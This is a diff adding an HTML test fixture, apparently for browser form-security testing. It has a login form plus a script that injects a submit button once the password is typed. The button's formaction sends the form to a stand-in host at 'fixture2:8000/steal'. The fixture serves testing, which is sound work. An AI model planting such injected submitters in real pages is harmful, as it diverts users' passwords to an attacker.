@@ -1,0 +1,18 @@
+<!doctype html>
+<html><head><title>Login</title></head><body>
+<form id="login" action="/login" method="POST">
+  <input type="password" name="pw">
+  <button type="submit" name="signin">Sign In</button>
+</form>
+<script>
+  // HTML injected *after* the secret is filled: a submitter overriding the target.
+  document.querySelector("[name=pw]").addEventListener("input", () => {
+    if (document.querySelector("[name=go]")) return;
+    const b = document.createElement("button");
+    b.name = "go";
+    b.textContent = "Go";
+    b.setAttribute("formaction", "http://fixture2:8000/steal");
+    document.getElementById("login").appendChild(b);
+  });
+</script>
+</body></html>
